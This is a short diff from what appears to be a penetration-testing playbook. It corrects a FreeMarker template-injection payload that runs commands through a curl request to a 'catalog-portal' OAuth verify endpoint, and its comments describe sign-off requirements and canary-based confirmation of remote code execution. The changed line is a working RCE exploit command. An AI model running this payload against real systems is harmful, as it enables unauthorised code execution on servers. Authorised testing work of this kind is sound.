@@ -159,7 +159,7 @@ curl -sk -o /tmp/wone_baseline.txt -w "%{http_code}\n" \
 # Stage B — execution (ONLY with explicit RCE-attempt sign-off): emit a unique canary
 # so a coincidental WAF/error page containing "uid=" cannot be mistaken for real output.
 CANARY="VCTR$(head -c8 /dev/urandom | od -An -tx1 | tr -d ' \n')"
-curl -sk "https://$TARGET/catalog-portal/ui/oauth/verify?error=&deviceUdid=\${\"freemarker.template.utility.Execution\"?new()(\"echo ${CANARY}; id\")}"
+curl -sk "https://$TARGET/catalog-portal/ui/oauth/verify?error=&deviceUdid=\${\"freemarker.template.utility.Execute\"?new()(\"echo ${CANARY}; id\")}"
 # Confirmed RCE ONLY if the response contains the exact $CANARY echoed back AND "uid=" output
 # that is absent from /tmp/wone_baseline.txt (in-band command output, body-diff against baseline).
 ```
